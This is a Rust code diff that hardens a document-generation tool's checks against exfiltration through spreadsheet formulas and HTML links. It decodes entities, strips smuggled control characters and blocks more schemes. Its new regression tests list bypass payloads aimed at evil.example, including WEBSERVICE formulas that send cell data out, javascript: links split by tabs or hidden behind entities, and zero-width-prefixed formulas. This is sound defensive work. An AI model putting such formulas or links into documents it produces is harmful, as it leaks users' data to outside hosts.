@@ -440,18 +440,29 @@ fn unquote_formula_string_literal(arg: &str) -> Option<String> {
     Some(out)
 }
 
+fn strip_scheme_noise(s: &str) -> String {
+    s.chars()
+        .filter(|c| {
+            !c.is_control() && !c.is_whitespace() && !super::prompt::is_smuggled_control_char(*c)
+        })
+        .collect::<String>()
+        .to_ascii_lowercase()
+}
+
 fn is_external_http_scheme(s: &str) -> bool {
-    let lower = s.trim().to_ascii_lowercase();
+    let lower = strip_scheme_noise(s);
     lower.starts_with("http://") || lower.starts_with("https://")
 }
 
 fn is_dangerous_hyperlink_scheme(s: &str) -> bool {
-    let lower = s.trim().to_ascii_lowercase();
+    let lower = strip_scheme_noise(s);
     lower.starts_with("javascript:")
         || lower.starts_with("vbscript:")
         || lower.starts_with("file:")
         || lower.starts_with("data:")
         || lower.starts_with("cmd:")
+        || lower.starts_with("//")
+        || lower.starts_with("\\\\")
 }
 
 /// Validates a spreadsheet formula or cell value against network/DDE/hyperlink exfiltration.
@@ -461,7 +472,17 @@ pub fn check_formula_exfiltration(
     allowed_urls: &[String],
     taint: SessionTaint,
 ) -> Result<(), String> {
-    let trimmed = raw.trim_start();
+    let first_non_smuggled = raw
+        .chars()
+        .find(|&c| !c.is_whitespace() && !super::prompt::is_smuggled_control_char(c));
+    let Some(first_ch) = first_non_smuggled else {
+        return Ok(());
+    };
+    if !matches!(first_ch, '=' | '+' | '-' | '@') {
+        return Ok(());
+    }
+    let clean_full = strip_smuggling_and_check_depth(raw)?;
+    let trimmed = clean_full.trim_start();
     let Some(first) = trimmed.as_bytes().first().copied() else {
         return Ok(());
     };
@@ -479,8 +500,7 @@ pub fn check_formula_exfiltration(
             return Ok(());
         }
     }
-    let clean = strip_smuggling_and_check_depth(trimmed)?;
-    let expr = &clean[1..];
+    let expr = &trimmed[1..];
     if has_dde_pipe_syntax(expr) {
         return Err(
             "보안 정책으로 DDE/명령 파이프 수식(=cmd|... 등)이 차단되었습니다. 안전한 로컬 수식만 사용하세요."
@@ -528,10 +548,16 @@ pub fn check_formula_exfiltration(
             if look < bytes.len() && bytes[look] == b'(' {
                 let raw_name = &expr[start..ident_end];
                 let upper = raw_name.to_ascii_uppercase();
-                let canonical = upper
-                    .strip_prefix("_XLFN.")
-                    .or_else(|| upper.strip_prefix("_XLWS."))
-                    .unwrap_or(&upper);
+                let mut canonical = upper.as_str();
+                loop {
+                    if let Some(rest) = canonical.strip_prefix("_XLFN.") {
+                        canonical = rest;
+                    } else if let Some(rest) = canonical.strip_prefix("_XLWS.") {
+                        canonical = rest;
+                    } else {
+                        break;
+                    }
+                }
                 if BLOCKED_FORMULA_FUNCTIONS.contains(&canonical) {
                     return Err(format!(
                         "보안 정책으로 외부 네트워크·유출 위험 수식(={canonical})이 차단되었습니다. 로컬 계산 수식만 사용하세요."
@@ -593,7 +619,7 @@ pub fn check_formula_exfiltration(
 
 /// Scans DOC/HWP HTML or inline markup for `<a ... href="...">` external links and blocks
 /// newly introduced `http(s)://` URLs (when untrusted or absent from prompt/context) as well as
-/// dangerous schemes (`javascript:`, `vbscript:`, `data:`).
+/// dangerous schemes (`javascript:`, `vbscript:`, `data:`, `file:`, protocol-relative `//`, UNC `\\`).
 pub fn check_doc_external_href(
     text: &str,
     allowed_urls: &[String],
@@ -603,29 +629,36 @@ pub fn check_doc_external_href(
         return Ok(());
     }
     let clean = super::prompt::sanitize_untrusted_text(text);
-    let lower = clean.to_ascii_lowercase();
-    let bytes = lower.as_bytes();
+    let bytes = clean.as_bytes();
     let mut i = 0usize;
     while i < bytes.len() {
         if bytes[i] != b'<' {
             i += 1;
             continue;
         }
-        let Some(gt_rel) = lower[i..].find('>') else {
+        let Some(gt_abs) = find_html_tag_end(&clean, i) else {
             break;
         };
-        let tag_raw = &clean[i + 1..i + gt_rel];
-        let tag_lower = &lower[i + 1..i + gt_rel];
-        let trimmed_lower = tag_lower.trim_start();
-        let is_anchor = trimmed_lower == "a"
-            || trimmed_lower.strip_prefix('a').is_some_and(|rest| {
-                rest.starts_with(|c: char| c.is_ascii_whitespace() || c == '/')
-            });
+        let tag_raw = &clean[i + 1..gt_abs];
+        let trimmed_raw = tag_raw.trim_start();
+        let is_anchor = trimmed_raw
+            .as_bytes()
+            .first()
+            .is_some_and(|b| b.eq_ignore_ascii_case(&b'a'))
+            && trimmed_raw
+                .as_bytes()
+                .get(1)
+                .is_none_or(|b| b.is_ascii_whitespace() || *b == b'/');
         if is_anchor {
-            if let Some(href_val) = extract_href_attr(tag_raw, tag_lower) {
-                let compact: String = href_val
+            for href_val in extract_href_attrs(trimmed_raw) {
+                let decoded = decode_html_entities_for_url(href_val);
+                let compact: String = decoded
                     .chars()
-                    .filter(|c| !c.is_control() && !c.is_whitespace())
+                    .filter(|c| {
+                        !c.is_control()
+                            && !c.is_whitespace()
+                            && !super::prompt::is_smuggled_control_char(*c)
+                    })
                     .collect();
                 if compact.len() > MAX_INSPECT_URL_BYTES {
                     return Err(
@@ -654,47 +687,163 @@ pub fn check_doc_external_href(
                 }
             }
         }
-        i += gt_rel + 1;
+        i = gt_abs + 1;
     }
     Ok(())
 }
 
-fn extract_href_attr<'a>(tag_raw: &'a str, tag_lower: &str) -> Option<&'a str> {
-    let bytes = tag_lower.as_bytes();
-    let mut i = 0usize;
-    while i + 4 <= bytes.len() {
-        if &bytes[i..i + 4] == b"href" {
-            let left_ok = i == 0 || !bytes[i - 1].is_ascii_alphanumeric();
-            let mut p = i + 4;
-            while p < bytes.len() && bytes[p].is_ascii_whitespace() {
-                p += 1;
-            }
-            if left_ok && p < bytes.len() && bytes[p] == b'=' {
-                p += 1;
-                while p < bytes.len() && bytes[p].is_ascii_whitespace() {
-                    p += 1;
-                }
-                if p >= bytes.len() {
-                    return None;
-                }
-                let quote = bytes[p];
-                if quote == b'"' || quote == b'\'' {
-                    let start = p + 1;
-                    let end = tag_lower[start..]
-                        .find(char::from(quote))
-                        .map_or(tag_raw.len(), |rel| start + rel);
-                    return Some(&tag_raw[start..end]);
-                }
-                let start = p;
-                let end = tag_lower[start..]
-                    .find(|c: char| c.is_ascii_whitespace() || c == '>')
-                    .map_or(tag_raw.len(), |rel| start + rel);
-                return Some(&tag_raw[start..end]);
-            }
+/// Finds the closing `>` of an HTML tag starting at `<` (`start`), ignoring `>` inside quoted attribute values.
+fn find_html_tag_end(s: &str, start: usize) -> Option<usize> {
+    let bytes = s.as_bytes();
+    let mut i = start + 1;
+    let mut quote: Option<u8> = None;
+    while i < bytes.len() {
+        let b = bytes[i];
+        match quote {
+            Some(q) if b == q => quote = None,
+            Some(_) => {}
+            None if b == b'"' || b == b'\'' => quote = Some(b),
+            None if b == b'>' => return Some(i),
+            None => {}
         }
         i += 1;
     }
     None
+}
+
+/// Extracts all genuine `href` attribute values from a tag slice starting at the tag name (e.g. `a title="..." href="..."`).
+fn extract_href_attrs(tag_from_name: &str) -> Vec<&str> {
+    let bytes = tag_from_name.as_bytes();
+    let mut i = 0usize;
+    // Skip tag name (e.g. `a`)
+    while i < bytes.len() && !bytes[i].is_ascii_whitespace() && bytes[i] != b'/' {
+        i += 1;
+    }
+    let mut out = Vec::new();
+    while i < bytes.len() {
+        while i < bytes.len() && (bytes[i].is_ascii_whitespace() || bytes[i] == b'/') {
+            i += 1;
+        }
+        if i >= bytes.len() {
+            break;
+        }
+        let name_start = i;
+        while i < bytes.len()
+            && !bytes[i].is_ascii_whitespace()
+            && !matches!(bytes[i], b'=' | b'/' | b'>')
+        {
+            i += 1;
+        }
+        let attr_name = &tag_from_name[name_start..i];
+        while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+            i += 1;
+        }
+        let mut attr_val: Option<&str> = None;
+        if i < bytes.len() && bytes[i] == b'=' {
+            i += 1;
+            while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+                i += 1;
+            }
+            if i < bytes.len() {
+                let b = bytes[i];
+                if b == b'"' || b == b'\'' {
+                    let q = b;
+                    let val_start = i + 1;
+                    i += 1;
+                    while i < bytes.len() && bytes[i] != q {
+                        i += 1;
+                    }
+                    attr_val = Some(&tag_from_name[val_start..i]);
+                    if i < bytes.len() {
+                        i += 1;
+                    }
+                } else {
+                    let val_start = i;
+                    while i < bytes.len() && !bytes[i].is_ascii_whitespace() && bytes[i] != b'>' {
+                        i += 1;
+                    }
+                    attr_val = Some(&tag_from_name[val_start..i]);
+                }
+            }
+        }
+        if attr_name.eq_ignore_ascii_case("href") {
+            if let Some(v) = attr_val {
+                out.push(v);
+            }
+        }
+    }
+    out
+}
+
+/// Decodes numeric (`&#104;`, `&#x73;`) and common named HTML character references inside URL attributes.
+fn decode_html_entities_for_url(raw: &str) -> String {
+    if !raw.contains('&') {
+        return raw.to_string();
+    }
+    let bytes = raw.as_bytes();
+    let mut out = String::with_capacity(raw.len());
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'&' {
+            if i + 2 < bytes.len() && bytes[i + 1] == b'#' {
+                let is_hex = matches!(bytes[i + 2], b'x' | b'X');
+                let digits_start = if is_hex { i + 3 } else { i + 2 };
+                let mut j = digits_start;
+                while j < bytes.len()
+                    && j - digits_start < 7
+                    && (if is_hex {
+                        bytes[j].is_ascii_hexdigit()
+                    } else {
+                        bytes[j].is_ascii_digit()
+                    })
+                {
+                    j += 1;
+                }
+                if j > digits_start {
+                    let num_str = &raw[digits_start..j];
+                    let radix = if is_hex { 16 } else { 10 };
+                    if let Ok(code) = u32::from_str_radix(num_str, radix) {
+                        if let Some(ch) = char::from_u32(code) {
+                            out.push(ch);
+                            i = if j < bytes.len() && bytes[j] == b';' {
+                                j + 1
+                            } else {
+                                j
+                            };
+                            continue;
+                        }
+                    }
+                }
+            } else if let Some(semi_rel) = raw[i + 1..].find(';') {
+                if semi_rel <= 12 {
+                    let name = &raw[i + 1..i + 1 + semi_rel];
+                    let decoded = match name.to_ascii_lowercase().as_str() {
+                        "amp" => Some('&'),
+                        "colon" => Some(':'),
+                        "sol" => Some('/'),
+                        "bsol" => Some('\\'),
+                        "tab" => Some('\t'),
+                        "newline" => Some('\n'),
+                        "quot" => Some('"'),
+                        "apos" => Some('\''),
+                        "lt" => Some('<'),
+                        "gt" => Some('>'),
+                        "nbsp" => Some(' '),
+                        _ => None,
+                    };
+                    if let Some(ch) = decoded {
+                        out.push(ch);
+                        i += 1 + semi_rel + 1;
+                        continue;
+                    }
+                }
+            }
+        }
+        let ch = raw[i..].chars().next().unwrap_or(' ');
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    out
 }
 
 #[cfg(test)]
@@ -790,6 +939,43 @@ mod tests {
             untrusted
         )
         .is_ok());
+
+        // B1 regression: quoted `>`, attribute-embedded `href=`, HTML entities, protocol-relative `//`, UNC `\\`
+        for bypass in [
+            r#"<a title="x>y" href="https://evil.example/leak">클릭</a>"#,
+            r##"<a title="href=#ok" href="https://evil.example/leak">클릭</a>"##,
+            r#"<a href="&#104;ttps://evil.example/leak">클릭</a>"#,
+            r#"<a href="java&#x73;cript:alert(1)">클릭</a>"#,
+            r#"<a href="javascript&colon;alert(1)">클릭</a>"#,
+            r#"<a href="//evil.example/leak">클릭</a>"#,
+            r#"<a href="\\evil.example\share">클릭</a>"#,
+        ] {
+            assert!(
+                check_doc_external_href(bypass, &allowed, trusted).is_err(),
+                "must block doc href bypass: {bypass}"
+            );
+        }
+    }
+
+    #[test]
+    fn blocks_b1_formula_prefix_loop_smuggling_and_scheme_bypasses() {
+        let trusted = SessionTaint::default();
+        let allowed = vec!["https://docs.example.kr/guide".to_string()];
+        for bypass in [
+            "=_xlfn._xlws.WEBSERVICE(\"https://evil.example/?d=\"&A1)",
+            "=_xlfn._xlws.HYPERLINK(\"https://evil.example/leak\", \"x\")",
+            "\u{200B}=WEBSERVICE(\"https://evil.example\")",
+            "\u{202E}=IMPORTDATA(\"https://evil.example\")",
+            "=HYPERLINK(\"java\tscript:alert(1)\", \"x\")",
+            "=HYPERLINK(\"java\nscript:alert(1)\", \"x\")",
+            "=HYPERLINK(\"//evil.example/leak\", \"x\")",
+            "=HYPERLINK(\"\\\\evil.example\\share\", \"x\")",
+        ] {
+            assert!(
+                check_formula_exfiltration(bypass, &allowed, trusted).is_err(),
+                "must block formula bypass: {bypass:?}"
+            );
+        }
     }
 
     #[test]
